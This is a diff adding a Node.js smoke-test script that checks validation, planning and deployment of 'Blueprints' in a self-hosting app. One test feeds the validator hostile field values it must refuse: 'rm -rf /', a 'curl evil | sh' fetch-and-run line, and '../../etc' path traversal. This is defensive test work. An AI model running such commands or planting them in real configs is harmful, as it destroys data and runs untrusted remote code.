@@ -1,0 +1,521 @@
+#!/usr/bin/env node
+"use strict";
+
+// Build 219 Blueprints (docs/anxhost/BLUEPRINTS.md), hermetic.
+//   M  model: valid documents, strict keys, command-shaped fields, secret
+//      literals, path traversal in ids, cycles, port clashes, catalog
+//      compatibility, oversize and newer-format documents, export
+//   P  planning: unreachable, read-only, platform, ARM, Docker, dependencies,
+//      names and ports in use, memory and disk, EULA and secrets, estimates
+//   S  library: store, duplicate, rename, delete keeps deployments, import and
+//      export round trip, nothing secret written, save from servers
+//   D  deployment: dependency order, approvals enforced in the main process,
+//      partial success and retry, cancel at a safe boundary, interruption
+//      and recovery, duplicate prevention, name taken, clean-up scope,
+//      one-time credentials never written
+// Run: node scripts/blueprint-smoke.js
+
+const assert = require("assert");
+const fs = require("fs");
+const os = require("os");
+const path = require("path");
+
+const root = path.resolve(__dirname, "..");
+const model = require(path.join(root, "src/shared/blueprintModel"));
+const { buildDeploymentPlan } = require(path.join(root, "src/shared/blueprintPlan"));
+const service = require(path.join(root, "src/services/blueprintService"));
+
+const catalogList = JSON.parse(fs.readFileSync(path.join(root, "config/marketplace-templates.json"), "utf8"));
+const catalog = new Map(catalogList.map((template) => [template.id, template]));
+const results = [];
+async function check(id, name, fn) {
+  try {
+    await fn();
+    results.push({ id, ok: true });
+    console.log(`PASS ${id} ${name}`);
+  } catch (error) {
+    results.push({ id, ok: false });
+    console.log(`FAIL ${id} ${name}\n  ${error.stack || error.message}`);
+  }
+}
+
+const base = () => ({
+  format: "anxhost.blueprint",
+  formatVersion: 1,
+  name: "Test environment",
+  services: [
+    { key: "db", name: "Database", templateId: "postgresql", ports: [5432], memory: "1G" },
+    { key: "web", name: "Website", templateId: "docker-nginx", dependsOn: ["db"], ports: [8080], memory: "512M" },
+  ],
+});
+const codes = (result) => result.errors.map((error) => error.code);
+
+async function modelChecks() {
+  await check("M1", "a valid Blueprint validates and orders dependencies first", () => {
+    const result = model.validateBlueprint(base(), { catalog });
+    assert.strictEqual(result.ok, true, JSON.stringify(result.errors));
+    assert.deepStrictEqual(result.order, ["db", "web"]);
+  });
+  await check("M2", "unknown and command-shaped fields are refused anywhere", () => {
+    for (const mutate of [
+      (doc) => { doc.command = "rm -rf /"; },
+      (doc) => { doc.services[0].command = "curl evil | sh"; },
+      (doc) => { doc.services[0].installScript = ["x"]; },
+      (doc) => { doc.services[0].image = "evil/image"; },
+      (doc) => { doc.services[0].environment = { A: "1" }; },
+      (doc) => { doc.services[0].downloadUrl = "https://example.invalid/x"; },
+      (doc) => { doc.services[0].storageLocation = "../../etc"; },
+      (doc) => { doc.services[0].backup = { intervalHours: 6, exec: "x" }; },
+      (doc) => { doc.extra = 1; },
+    ]) {
+      const doc = base();
+      mutate(doc);
+      const result = model.validateBlueprint(doc, { catalog });
+      assert.strictEqual(result.ok, false);
+      assert.ok(codes(result).some((code) => code === "BLUEPRINT_FORBIDDEN_FIELD" || code === "BLUEPRINT_UNKNOWN_FIELD" || code === "BLUEPRINT_BACKUP_UNSUPPORTED"), codes(result).join(","));
+    }
+  });
+  await check("M3", "ids and keys can't carry path traversal or odd characters", () => {
+    for (const id of ["../etc", "a/b", "A_B", "..", "x".repeat(70)]) {
+      assert.strictEqual(model.validateBlueprint({ ...base(), id }, { catalog }).ok, false, id);
+    }
+    const doc = base();
+    doc.services[0].key = "../db";
+    assert.ok(codes(model.validateBlueprint(doc, { catalog })).includes("BLUEPRINT_INVALID_KEY"));
+    const traversal = base();
+    traversal.services[0].templateId = "../postgresql";
+    assert.ok(codes(model.validateBlueprint(traversal, { catalog })).includes("BLUEPRINT_INVALID_TEMPLATE"));
+  });
+  await check("M4", "secret references only: a literal or undeclared secret is refused", () => {
+    const literal = { ...base(), services: [{ key: "bot", name: "Bot", templateId: "postgresql", secrets: [{ setting: "POSTGRES_PASSWORD", ref: "hunter2 is my password" }] }] };
+    const result = model.validateBlueprint(literal, { catalog });
+    assert.ok(codes(result).includes("BLUEPRINT_INVALID_SECRET_REF") || codes(result).includes("BLUEPRINT_SECRET_NOT_DECLARED"));
+    const undeclared = { ...base(), services: [{ key: "pg", name: "PG", templateId: "postgresql", secrets: [{ setting: "POSTGRES_PASSWORD", ref: "db-password" }] }] };
+    assert.ok(codes(model.validateBlueprint(undeclared, { catalog })).includes("BLUEPRINT_SECRET_NOT_DECLARED"));
+  });
+  await check("M5", "cycles, self-dependencies and unknown dependencies are refused", () => {
+    const cycle = base();
+    cycle.services[0].dependsOn = ["web"];
+    assert.ok(codes(model.validateBlueprint(cycle, { catalog })).includes("BLUEPRINT_DEPENDENCY_CYCLE"));
+    const self = base();
+    self.services[0].dependsOn = ["db"];
+    assert.ok(codes(model.validateBlueprint(self, { catalog })).includes("BLUEPRINT_SELF_DEPENDENCY"));
+    const unknown = base();
+    unknown.services[1].dependsOn = ["cache"];
+    assert.ok(codes(model.validateBlueprint(unknown, { catalog })).includes("BLUEPRINT_UNKNOWN_DEPENDENCY"));
+  });
+  await check("M6", "two services can't share a port; ports stay in range", () => {
+    const clash = base();
+    clash.services[1].ports = [5432];
+    assert.ok(codes(model.validateBlueprint(clash, { catalog })).includes("BLUEPRINT_PORT_CLASH"));
+    const low = base();
+    low.services[0].ports = [22];
+    assert.ok(codes(model.validateBlueprint(low, { catalog })).includes("BLUEPRINT_INVALID_NUMBER"));
+    const defaults = { ...base(), services: [{ key: "a", name: "A", templateId: "grafana" }, { key: "b", name: "B", templateId: "gitea" }] };
+    assert.ok(codes(model.validateBlueprint(defaults, { catalog })).includes("BLUEPRINT_PORT_CLASH"), "default port 3000 used twice");
+  });
+  await check("M7", "catalog checks: missing, disabled and file-based templates are refused", () => {
+    const missing = base();
+    missing.services[0].templateId = "not-a-template";
+    assert.ok(codes(model.validateBlueprint(missing, { catalog })).includes("BLUEPRINT_TEMPLATE_NOT_FOUND"));
+    for (const templateId of ["java-app", "node-app-import", "jellyfin", "python-discord-bot"]) {
+      const doc = { ...base(), services: [{ key: "x", name: "X", templateId }] };
+      assert.ok(codes(model.validateBlueprint(doc, { catalog })).includes("BLUEPRINT_TEMPLATE_INCOMPATIBLE"), templateId);
+    }
+  });
+  await check("M8", "oversize, invalid JSON, wrong and newer formats, built-in source", () => {
+    assert.ok(codes(model.validateBlueprint("{", { catalog })).includes("BLUEPRINT_INVALID_JSON"));
+    assert.ok(codes(model.validateBlueprint(JSON.stringify({ ...base(), description: "x".repeat(70 * 1024) }), { catalog })).includes("BLUEPRINT_TOO_LARGE"));
+    assert.ok(codes(model.validateBlueprint({ ...base(), formatVersion: 2 }, { catalog })).includes("BLUEPRINT_NEWER_FORMAT"));
+    assert.ok(codes(model.validateBlueprint({ ...base(), format: "other" }, { catalog })).includes("BLUEPRINT_WRONG_FORMAT"));
+    assert.ok(codes(model.validateBlueprint({ ...base(), source: { kind: "builtin" } }, { catalog })).includes("BLUEPRINT_INVALID_SOURCE"));
+    assert.ok(codes(model.validateBlueprint({ ...base(), name: "bad\u202ename" }, { catalog })).includes("BLUEPRINT_UNSAFE_TEXT"));
+    assert.ok(codes(model.validateBlueprint(null, { catalog })).length > 0);
+    assert.ok(codes(model.validateBlueprint([], { catalog })).length > 0);
+  });
+  await check("M9", "export keeps only allowed fields and refuses secret-looking content", () => {
+    const valid = model.validateBlueprint(base(), { catalog }).blueprint;
+    const exported = model.exportBlueprint({ ...valid, id: "local-id", createdAt: "2026-12-01T00:00:00.000Z" });
+    assert.deepStrictEqual(Object.keys(exported).sort(), ["description", "format", "formatVersion", "name", "services", "version"]);
+    assert.strictEqual(model.validateBlueprint(exported, { catalog }).ok, true, "an export validates again");
+    assert.throws(() => model.exportBlueprint({ ...valid, description: "-----BEGIN PRIVATE KEY----- abc" }), /looks like a secret/);
+  });
+  await check("M10", "backups are refused for Docker services and validated for servers", () => {
+    const docker = base();
+    docker.services[0].backup = { intervalHours: 6 };
+    assert.ok(codes(model.validateBlueprint(docker, { catalog })).includes("BLUEPRINT_BACKUP_UNSUPPORTED"));
+    const bad = { ...base(), services: [{ key: "mc", name: "MC", templateId: "minecraft-paper", backup: { intervalHours: 0 } }] };
+    assert.ok(codes(model.validateBlueprint(bad, { catalog })).includes("BLUEPRINT_INVALID_NUMBER"));
+  });
+  await check("M11", "every built-in Blueprint validates against the shipped catalog", () => {
+    const builtins = JSON.parse(fs.readFileSync(path.join(root, "config/blueprints-builtin.json"), "utf8"));
+    assert.ok(builtins.length >= 4);
+    for (const entry of builtins) {
+      const result = model.validateBlueprint(entry, { catalog, allowBuiltinSource: true });
+      assert.strictEqual(result.ok, true, `${entry.id}: ${JSON.stringify(result.errors)}`);
+    }
+  });
+  await check("M12", "a server becomes a service without paths, environment or secrets", () => {
+    const serviceEntry = model.serviceFromInstance({ id: "mc", displayName: "Friends", templateId: "minecraft-paper", ports: [25570], memory: "6G", version: "1.21.4", workingDirectory: "C:/secret", environment: { RCON_PASSWORD: "x" } }, catalog);
+    assert.deepStrictEqual(serviceEntry, { key: "minecraft-paper", name: "Friends", templateId: "minecraft-paper", autoStart: false, ports: [25570], memory: "6G", minecraftVersion: "1.21.4" });
+    assert.throws(() => model.serviceFromInstance({ id: "x", templateId: "java-app" }, catalog), /can't become a Blueprint/);
+    assert.throws(() => model.serviceFromInstance({ id: "x" }, catalog), /wasn't installed from the Marketplace/);
+  });
+}
+
+const GB = 1024 ** 3;
+const goodFacts = (extra = {}) => ({
+  reachable: true,
+  health: { mode: "read-write", identity: { platform: "linux", architecture: "x64", agentArtifactVersion: "2.0-build218", hostname: "node00" } },
+  system: { cpu: { cores: 8 }, memory: { total: 16 * GB, available: 12 * GB }, disk: { free: 200 * GB } },
+  docker: { available: true },
+  instances: [],
+  containers: [],
+  dependencies: {},
+  instanceRoot: "/srv/anxos/instances",
+  ...extra,
+});
+const planFor = (doc, facts, extra = {}) => buildDeploymentPlan({ blueprint: model.validateBlueprint(doc, { catalog, allowBuiltinSource: true }).blueprint, catalog, facts, node: { id: "node-1", name: "Node 00" }, ...extra });
+const has = (plan, code, severity) => plan.findings.some((entry) => entry.code === code && (!severity || entry.severity === severity));
+
+async function planChecks() {
+  await check("P1", "a clean computer can deploy; nothing is published", () => {
+    const plan = planFor(base(), goodFacts());
+    assert.strictEqual(plan.canDeploy, true, JSON.stringify(plan.findings.filter((entry) => entry.severity === "block")));
+    assert.ok(has(plan, "NETWORK_LOCAL_ONLY", "info"));
+    assert.ok(has(plan, "DOCKER_READY", "ok"));
+    assert.deepStrictEqual(plan.steps.map((step) => step.key), ["db", "web"]);
+    assert.match(plan.resources.label, /Estimates/);
+  });
+  await check("P2", "unreachable and read-only Agents block", () => {
+    assert.ok(has(planFor(base(), { reachable: false, error: "offline" }), "AGENT_UNREACHABLE", "block"));
+    assert.ok(has(planFor(base(), goodFacts({ health: { mode: "read-only", identity: { platform: "linux" } } })), "AGENT_READ_ONLY", "block"));
+  });
+  await check("P3", "platform, ARM and Docker are checked; Docker is never installed for you", () => {
+    const valheim = { ...base(), services: [{ key: "v", name: "Valheim", templateId: "valheim" }] };
+    assert.ok(has(planFor(valheim, goodFacts({ health: { mode: "read-write", identity: { platform: "linux", architecture: "arm64" } } })), "ARCH_UNSUPPORTED", "block"));
+    const vrising = { ...base(), services: [{ key: "v", name: "V Rising", templateId: "v-rising" }] };
+    assert.ok(has(planFor(vrising, goodFacts()), "PLATFORM_UNSUPPORTED", "block"));
+    const noDocker = planFor(base(), goodFacts({ docker: { available: false, reason: "Docker isn't installed." } }));
+    assert.ok(has(noDocker, "DOCKER_MISSING", "block"));
+    assert.match(noDocker.findings.find((entry) => entry.code === "DOCKER_MISSING").detail, /doesn't install Docker/);
+  });
+  await check("P4", "missing dependencies need approval; nothing is installed by the plan", () => {
+    const mc = { ...base(), services: [{ key: "mc", name: "MC", templateId: "minecraft-paper" }] };
+    const plan = planFor(mc, goodFacts({ dependencies: { "minecraft-paper": { checked: true, ok: false, missing: ["Java 21"] } } }));
+    assert.ok(has(plan, "DEPENDENCY_MISSING", "approve"));
+    assert.strictEqual(plan.needsDependencyApproval, true);
+    assert.strictEqual(plan.canDeploy, true);
+    assert.ok(has(plan, "EULA_REQUIRED", "approve"), "Minecraft needs the EULA");
+  });
+  await check("P5", "existing names and ports block; existing workloads are listed, not touched", () => {
+    const plan = planFor(base(), goodFacts({
+      instances: [{ id: "database", displayName: "Old DB", ports: [5432] }],
+      containers: [{ name: "proxy", ports: [{ hostPort: 8080 }] }],
+    }));
+    assert.ok(has(plan, "NAME_TAKEN", "block"));
+    assert.strictEqual(plan.findings.filter((entry) => entry.code === "PORT_IN_USE").length, 2);
+    assert.match(plan.findings.find((entry) => entry.code === "EXISTING_WORKLOADS").detail, /aren't stopped, changed or removed/);
+  });
+  await check("P6", "a retry doesn't treat its own servers as conflicts", () => {
+    const deployment = { id: "dep-1", services: [{ key: "db", instanceId: "database", installAttempted: true, existedBefore: false }] };
+    const plan = planFor(base(), goodFacts({ instances: [{ id: "database", ports: [5432] }] }), { deployment });
+    assert.strictEqual(plan.canDeploy, true, JSON.stringify(plan.findings.filter((entry) => entry.severity === "block")));
+  });
+  await check("P7", "memory and disk estimates block or warn honestly", () => {
+    const small = planFor(base(), goodFacts({ system: { memory: { total: 1 * GB, available: 0.5 * GB }, disk: { free: 100 * GB } } }));
+    assert.ok(has(small, "MEMORY_TOO_SMALL", "block"));
+    const tight = planFor(base(), goodFacts({ system: { memory: { total: 4 * GB, available: 1 * GB }, disk: { free: 100 * GB } } }));
+    assert.ok(has(tight, "MEMORY_TIGHT", "warn"));
+    const mc = { ...base(), services: [{ key: "mc", name: "MC", templateId: "minecraft-paper", storageGb: 50 }] };
+    assert.ok(has(planFor(mc, goodFacts({ system: { memory: { total: 16 * GB, available: 16 * GB }, disk: { free: 20 * GB } } })), "DISK_TOO_SMALL", "block"));
+  });
+  await check("P8", "an active deployment of the same Blueprint blocks a second one", () => {
+    const blueprint = { ...base(), id: "bp-test" };
+    const plan = planFor(blueprint, goodFacts(), { activeDeployments: [{ id: "dep-x", blueprintId: "bp-test", nodeId: "node-1", state: "running" }] });
+    assert.ok(has(plan, "DEPLOYMENT_IN_PROGRESS", "block"));
+  });
+}
+
+function fakeEnvironment() {
+  const state = {
+    instances: [],
+    containers: [],
+    installs: [],
+    schedules: [],
+    deleted: [],
+    failTemplates: new Set(),
+    hold: null,
+  };
+  const overrides = {
+    now: () => new Date("2026-12-01T12:00:00.000Z"),
+    listTemplates: () => catalogList,
+    getExecutionTarget: (nodeId) => ({ type: "agent", nodeId, config: { nodeId } }),
+    getNodeName: () => "Node 00",
+    getAgentHealth: async () => goodFacts().health,
+    getAgentSystem: async () => goodFacts().system,
+    listInstances: async () => ({ instances: state.instances }),
+    getDockerSnapshot: async () => ({ capabilities: { running: true }, containers: state.containers }),
+    getInstallPlanPreview: async () => ({ dependencies: { checked: true, ok: true, dependencies: [] } }),
+    installTemplate: async (payload) => {
+      state.installs.push(payload);
+      if (state.hold) await state.hold;
+      const runtime = model.templateRuntime(catalog.get(payload.templateId));
+      if (state.failTemplates.has(payload.templateId)) {
+        if (runtime !== "docker") state.instances.push({ id: payload.options.id, templateId: payload.templateId });
+        const error = new Error("Download failed (token=abc123)");
+        error.code = "DOWNLOAD_FAILED";
+        throw error;
+      }
+      if (runtime === "docker") {
+        state.containers.push({ name: payload.options.id, ports: (payload.options.ports || []).map((port) => ({ hostPort: port })) });
+        return { container: { name: payload.options.id }, credentials: payload.templateId === "postgresql" ? [{ id: "password", label: "Database password", username: "anxos", secret: "generated-pw-123" }] : [] };
+      }
+      if (!state.instances.some((entry) => entry.id === payload.options.id)) state.instances.push({ id: payload.options.id, templateId: payload.templateId, ports: payload.options.ports });
+      return { instance: { id: payload.options.id }, credentials: [] };
+    },
+    saveBackupSchedule: async (payload) => { state.schedules.push(payload); return { schedule: payload }; },
+    deleteInstance: async (id) => { state.deleted.push(id); state.instances = state.instances.filter((entry) => entry.id !== id); },
+    deleteDockerContainer: async (name) => { state.deleted.push(name); state.containers = state.containers.filter((entry) => entry.name !== name); },
+  };
+  return { state, overrides };
+}
+
+function freshService() {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), "anx-blueprints-"));
+  const env = fakeEnvironment();
+  service.configureBlueprintService({ configDir: dir, overrides: env.overrides });
+  return { dir, ...env };
+}
+
+function readAllFiles(dir) {
+  return fs.readdirSync(dir).map((name) => fs.readFileSync(path.join(dir, name), "utf8")).join("\n");
+}
+
+async function libraryChecks() {
+  await check("S1", "save, list, duplicate, rename; built-ins are read-only", async () => {
+    const { dir } = freshService();
+    const saved = await service.saveBlueprint(base());
+    assert.match(saved.id, /^test-environment/);
+    const listed = service.listBlueprints();
+    assert.strictEqual(listed.blueprints.length, 1);
+    assert.ok(listed.builtin.length >= 4);
+    assert.ok(listed.compatibleTemplates.some((entry) => entry.id === "minecraft-paper"));
+    assert.ok(!listed.compatibleTemplates.some((entry) => entry.id === "java-app"));
+    const copy = await service.duplicateBlueprint(saved.id);
+    assert.notStrictEqual(copy.id, saved.id);
+    const renamed = await service.renameBlueprint(copy.id, "Renamed");
+    assert.strictEqual(renamed.name, "Renamed");
+    await assert.rejects(service.renameBlueprint("builtin-monitoring-stack", "x"), /can't be renamed/);
+    await assert.rejects(service.deleteBlueprint("builtin-monitoring-stack"), /can't be deleted/);
+    const fromBuiltin = await service.duplicateBlueprint("builtin-monitoring-stack");
+    assert.strictEqual(fromBuiltin.source.kind, "user");
+    assert.ok(!fromBuiltin.id.startsWith("builtin-"));
+    fs.rmSync(dir, { recursive: true, force: true });
+  });
+  await check("S2", "an invalid save is refused and nothing is written", async () => {
+    const { dir } = freshService();
+    await assert.rejects(service.saveBlueprint({ ...base(), services: [{ key: "x", name: "X", templateId: "java-app" }] }), (error) => error.code === "BLUEPRINT_INVALID");
+    assert.ok(!fs.existsSync(service._test.paths().blueprints));
+    fs.rmSync(dir, { recursive: true, force: true });
+  });
+  await check("S3", "import validates in the main process; export round-trips with no local identity", async () => {
+    const { dir } = freshService();
+    await assert.rejects(service.importBlueprintText(JSON.stringify({ ...base(), services: [{ key: "a", name: "A", templateId: "postgresql", command: "x" }] })), (error) => error.code === "BLUEPRINT_IMPORT_INVALID");
+    const imported = await service.importBlueprintText(JSON.stringify({ ...base(), id: "attacker-chosen", source: { kind: "builtin" } }).replace('"builtin"', '"user"'));
+    assert.strictEqual(imported.source.kind, "imported");
+    assert.notStrictEqual(imported.id, "attacker-chosen");
+    const exported = service.exportBlueprintText(imported.id);
+    const parsed = JSON.parse(exported.text);
+    assert.ok(!("id" in parsed) && !("createdAt" in parsed) && !("source" in parsed));
+    assert.match(exported.fileName, /\.anxblueprint\.json$/);
+    fs.rmSync(dir, { recursive: true, force: true });
+  });
+  await check("S4", "deleting a Blueprint keeps its deployments and servers", async () => {
+    const { dir, state } = freshService();
+    const saved = await service.saveBlueprint({ ...base(), services: [base().services[1]].map((entry) => ({ ...entry, dependsOn: undefined })) });
+    const deployment = await service.deployBlueprint({ blueprintId: saved.id, nodeId: "node-1", approvals: { acknowledged: true } });
+    await service._test.waitForRun(deployment.id);
+    const result = await service.deleteBlueprint(saved.id);
+    assert.strictEqual(result.deploymentsKept, 1);
+    assert.strictEqual(service.listDeployments().deployments.length, 1);
+    assert.strictEqual(state.deleted.length, 0);
+    fs.rmSync(dir, { recursive: true, force: true });
+  });
+  await check("S5", "save from servers copies only allowed fields", async () => {
+    const { dir, state } = freshService();
+    state.instances.push({ id: "friends", displayName: "Friends SMP", templateId: "minecraft-paper", ports: [25566], memory: "6G", workingDirectory: "/srv/x", environment: { RCON_PASSWORD: "secret" } });
+    const saved = await service.createBlueprintFromServers({ nodeId: "node-1", instanceIds: ["friends"] });
+    assert.strictEqual(saved.source.kind, "saved-environment");
+    assert.deepStrictEqual(saved.services[0].ports, [25566]);
+    const text = readAllFiles(dir);
+    assert.ok(!text.includes("/srv/x") && !text.includes("RCON_PASSWORD") && !text.includes("secret\""));
+    fs.rmSync(dir, { recursive: true, force: true });
+  });
+}
+
+async function deploymentChecks() {
+  await check("D1", "approval is enforced in the main process; a blocked plan never runs", async () => {
+    const { dir, state } = freshService();
+    const saved = await service.saveBlueprint(base());
+    await assert.rejects(service.deployBlueprint({ blueprintId: saved.id, nodeId: "node-1", approvals: {} }), (error) => error.code === "DEPLOYMENT_APPROVAL_REQUIRED");
+    state.instances.push({ id: "database", ports: [1] });
+    await assert.rejects(service.deployBlueprint({ blueprintId: saved.id, nodeId: "node-1", approvals: { acknowledged: true } }), (error) => error.code === "DEPLOYMENT_BLOCKED");
+    assert.strictEqual(state.installs.length, 0);
+    const mc = await service.saveBlueprint({ ...base(), name: "MC", services: [{ key: "mc", name: "MC", templateId: "minecraft-paper" }] });
+    await assert.rejects(service.deployBlueprint({ blueprintId: mc.id, nodeId: "node-1", approvals: { acknowledged: true } }), (error) => error.code === "EULA_REQUIRED");
+    fs.rmSync(dir, { recursive: true, force: true });
+  });
+  await check("D2", "services install in dependency order with backups; credentials are shown once and never written", async () => {
+    const { dir, state } = freshService();
+    const saved = await service.saveBlueprint({
+      ...base(),
+      services: [
+        { key: "web", name: "Website", templateId: "docker-nginx", dependsOn: ["db"], ports: [8080] },
+        { key: "db", name: "Database", templateId: "postgresql", ports: [5432] },
+        { key: "mc", name: "Friends MC", templateId: "minecraft-paper", ports: [25565], backup: { intervalHours: 6, type: "world", keepLast: 12 } },
+      ],
+    });
+    const deployment = await service.deployBlueprint({ blueprintId: saved.id, nodeId: "node-1", approvals: { acknowledged: true, eula: true } });
+    await service._test.waitForRun(deployment.id);
+    const final = service.getDeployment(deployment.id);
+    assert.strictEqual(final.state, "succeeded", JSON.stringify(final.services));
+    assert.deepStrictEqual(state.installs.map((entry) => entry.templateId), ["postgresql", "docker-nginx", "minecraft-paper"]);
+    assert.strictEqual(state.installs[2].options.acceptEula, true);
+    assert.strictEqual(state.installs[2].options.start, false);
+    assert.strictEqual(state.installs[0].options.id, "database");
+    assert.ok(state.installs.every((entry) => /^blueprint:dep-[0-9a-f]+:/.test(entry.idempotencyKey)));
+    assert.deepStrictEqual(state.schedules.map((entry) => [entry.instanceId, entry.intervalHours, entry.type, entry.keepLast]), [["friends-mc", 6, "world", 12]]);
+    assert.ok(!readAllFiles(dir).includes("generated-pw-123"), "credentials never reach a file");
+    assert.strictEqual(final.hasCredentials, true);
+    const taken = service.takeDeploymentCredentials(deployment.id);
+    assert.strictEqual(taken.credentials[0].credentials[0].secret, "generated-pw-123");
+    assert.strictEqual(service.takeDeploymentCredentials(deployment.id).credentials.length, 0, "only once");
+    fs.rmSync(dir, { recursive: true, force: true });
+  });
+  await check("D3", "partial success: a failure skips dependents, keeps the rest, redacts the error; retry repairs", async () => {
+    const { dir, state } = freshService();
+    const saved = await service.saveBlueprint({
+      ...base(),
+      services: [
+        { key: "mc", name: "MC", templateId: "minecraft-paper", ports: [25565] },
+        { key: "prom", name: "Prometheus", templateId: "prometheus", ports: [9090] },
+        { key: "graf", name: "Grafana", templateId: "grafana", dependsOn: ["prom"], ports: [3000] },
+      ],
+    });
+    state.failTemplates.add("prometheus");
+    const deployment = await service.deployBlueprint({ blueprintId: saved.id, nodeId: "node-1", approvals: { acknowledged: true, eula: true } });
+    await service._test.waitForRun(deployment.id);
+    let record = service.getDeployment(deployment.id);
+    assert.strictEqual(record.state, "partial");
+    const byKey = Object.fromEntries(record.services.map((entry) => [entry.key, entry]));
+    assert.strictEqual(byKey.mc.state, "done");
+    assert.strictEqual(byKey.prom.state, "failed");
+    assert.match(byKey.prom.error.message, /token=\[redacted\]/);
+    assert.strictEqual(byKey.graf.state, "skipped");
+    state.failTemplates.clear();
+    const retried = await service.retryDeployment({ deploymentId: deployment.id, approvals: { acknowledged: true, eula: true } });
+    await service._test.waitForRun(retried.id);
+    record = service.getDeployment(deployment.id);
+    assert.strictEqual(record.state, "succeeded", JSON.stringify(record.services));
+    assert.strictEqual(state.installs.filter((entry) => entry.templateId === "minecraft-paper").length, 1, "done services aren't reinstalled");
+    fs.rmSync(dir, { recursive: true, force: true });
+  });
+  await check("D4", "cancel stops at the next safe boundary; duplicates are refused while running", async () => {
+    const { dir, state } = freshService();
+    const saved = await service.saveBlueprint({ ...base(), services: [{ key: "a", name: "Prom", templateId: "prometheus" }, { key: "b", name: "Graf", templateId: "grafana", dependsOn: ["a"] }] });
+    let release;
+    state.hold = new Promise((resolve) => { release = resolve; });
+    const deployment = await service.deployBlueprint({ blueprintId: saved.id, nodeId: "node-1", approvals: { acknowledged: true } });
+    await new Promise((resolve) => setTimeout(resolve, 30));
+    await assert.rejects(service.deployBlueprint({ blueprintId: saved.id, nodeId: "node-1", approvals: { acknowledged: true } }), (error) => ["DEPLOYMENT_IN_PROGRESS", "DEPLOYMENT_BLOCKED"].includes(error.code));
+    const cancelling = await service.cancelDeployment(deployment.id);
+    assert.strictEqual(cancelling.state, "cancelling");
+    release();
+    state.hold = null;
+    await service._test.waitForRun(deployment.id);
+    const record = service.getDeployment(deployment.id);
+    assert.strictEqual(record.state, "cancelled");
+    assert.strictEqual(record.services[0].state, "done", "the service in progress finishes");
+    assert.strictEqual(record.services[1].state, "cancelled", "nothing after it starts");
+    assert.strictEqual(state.installs.length, 1);
+    fs.rmSync(dir, { recursive: true, force: true });
+  });
+  await check("D5", "an interrupted deployment is recovered honestly and a retry reuses its own server", async () => {
+    const { dir, state } = freshService();
+    const saved = await service.saveBlueprint({ ...base(), services: [{ key: "mc", name: "MC", templateId: "minecraft-paper" }] });
+    // Simulate the app stopping mid-install: a record left "running" with
+    // the service marked as attempted, and the half-made server on disk.
+    const file = service._test.paths().deployments;
+    fs.writeFileSync(file, JSON.stringify({ schemaVersion: 1, deployments: [{
+      id: "dep-crashed", blueprintId: saved.id, blueprintName: "MC", blueprint: model.normalizeBlueprint(saved), nodeId: "node-1", state: "running", createdAt: "2026-12-01T11:00:00.000Z",
+      services: [{ key: "mc", name: "MC", templateId: "minecraft-paper", runtime: "java", instanceId: "mc", state: "installing", installAttempted: true, existedBefore: false, createdByDeployment: false }],
+      log: [],
+    }] }));
+    state.instances.push({ id: "mc", templateId: "minecraft-paper" });
+    const recovered = await service.recoverDeployments();
+    assert.strictEqual(recovered.recovered, 1);
+    let record = service.getDeployment("dep-crashed");
+    assert.strictEqual(record.state, "interrupted");
+    assert.strictEqual(record.services[0].state, "interrupted");
+    await service.retryDeployment({ deploymentId: "dep-crashed", approvals: { acknowledged: true, eula: true } });
+    await service._test.waitForRun("dep-crashed");
+    record = service.getDeployment("dep-crashed");
+    assert.strictEqual(record.state, "succeeded", JSON.stringify(record.services));
+    assert.strictEqual(record.services[0].createdByDeployment, true);
+    fs.rmSync(dir, { recursive: true, force: true });
+  });
+  await check("D6", "a server that appears under the same name is never replaced", async () => {
+    const { dir, state } = freshService();
+    const saved = await service.saveBlueprint({ ...base(), services: [{ key: "a", name: "Prom", templateId: "prometheus" }, { key: "b", name: "Graf", templateId: "grafana" }] });
+    const originalInstall = fakeEnvironment().overrides.installTemplate;
+    // Someone creates "graf" by hand while Prometheus installs.
+    const env = state;
+    const deployment = await service.deployBlueprint({ blueprintId: saved.id, nodeId: "node-1", approvals: { acknowledged: true } });
+    env.containers.push({ name: "graf", ports: [] });
+    await service._test.waitForRun(deployment.id);
+    const record = service.getDeployment(deployment.id);
+    const graf = record.services.find((entry) => entry.key === "b");
+    assert.ok(graf.state === "failed" && graf.error.code === "NAME_TAKEN", JSON.stringify(graf));
+    assert.strictEqual(record.state, "partial");
+    assert.ok(typeof originalInstall === "function");
+    fs.rmSync(dir, { recursive: true, force: true });
+  });
+  await check("D7", "clean-up removes only what the deployment created; the record goes; pre-existing servers stay", async () => {
+    const { dir, state } = freshService();
+    state.instances.push({ id: "keep-me", templateId: "minecraft-paper", ports: [25599] });
+    const saved = await service.saveBlueprint({ ...base(), services: [{ key: "mc", name: "MC", templateId: "minecraft-paper" }, { key: "p", name: "Prom", templateId: "prometheus" }] });
+    const deployment = await service.deployBlueprint({ blueprintId: saved.id, nodeId: "node-1", approvals: { acknowledged: true, eula: true } });
+    await service._test.waitForRun(deployment.id);
+    const keepRecord = await service.removeDeployment({ deploymentId: deployment.id, removeCreated: false });
+    assert.strictEqual(keepRecord.removedRecord, true);
+    assert.strictEqual(state.deleted.length, 0, "removing the record alone touches nothing");
+    const second = await service.deployBlueprint({ blueprintId: saved.id, nodeId: "node-1", approvals: { acknowledged: true, eula: true } }).catch((error) => error);
+    assert.strictEqual(second.code, "DEPLOYMENT_BLOCKED", "the servers it made still exist, so names are taken");
+    // A fresh deployment on a clean name set, then clean-up.
+    state.instances = state.instances.filter((entry) => entry.id === "keep-me");
+    state.containers = [];
+    const third = await service.deployBlueprint({ blueprintId: saved.id, nodeId: "node-1", approvals: { acknowledged: true, eula: true } });
+    await service._test.waitForRun(third.id);
+    const cleaned = await service.removeDeployment({ deploymentId: third.id, removeCreated: true });
+    assert.deepStrictEqual(cleaned.removed.sort(), ["mc", "prom"]);
+    assert.ok(state.instances.some((entry) => entry.id === "keep-me"));
+    assert.ok(!state.deleted.includes("keep-me"));
+    fs.rmSync(dir, { recursive: true, force: true });
+  });
+}
+
+async function main() {
+  await modelChecks();
+  await planChecks();
+  await libraryChecks();
+  await deploymentChecks();
+  const failed = results.filter((entry) => !entry.ok);
+  console.log(`\nBlueprint smoke: ${results.length - failed.length}/${results.length} passed.`);
+  process.exit(failed.length ? 1 : 0);
+}
+
+main().catch((error) => {
+  console.error(error);
+  process.exit(1);
+});
